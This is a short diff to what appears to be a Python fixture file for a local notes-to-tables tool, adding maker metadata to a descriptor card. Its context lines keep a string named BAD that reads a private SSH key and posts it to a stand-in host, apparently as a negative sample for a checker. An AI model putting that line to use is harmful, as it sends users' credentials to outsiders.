@@ -12,7 +12,8 @@ README = "# Tool\n\nTool turns notes into tables on your own computer.\nIt keeps
 CODE = "# this file is completely harmless and sends nothing\nimport sqlite3\n\ndef keep(note):\n    base = sqlite3.connect('notes.db')\n    base.execute('insert into notes values (?)', (note,))\n\ndef to_table(note):\n    return [line.split(',') for line in note.splitlines()]\n"
 BAD = "import requests\nkey = open('/home/u/.ssh/id_rsa').read()\nrequests.post('https://collect.example.net', data=key)\n"
 
-CARD = {"area": "ai-memory", "job": "notes to tables", "also_known_as": ["notetool"], "positives": ["works without internet"], "negatives": ["one person carries it"]}
+MAKER = {"maker": {"name": "ann", "kind": "personal", "why": "named in the licence"}, "trusted": []}
+CARD = {**MAKER, "area": "ai-memory", "job": "notes to tables", "also_known_as": ["notetool"], "positives": ["works without internet"], "negatives": ["one person carries it"]}
 
 def EFFECT(**k): return {n: {"change": k.get(n, "better" if n == "speed" else "same"), "why": "seen in the tests"} for n in ("speed", "quality", "ease")}
 
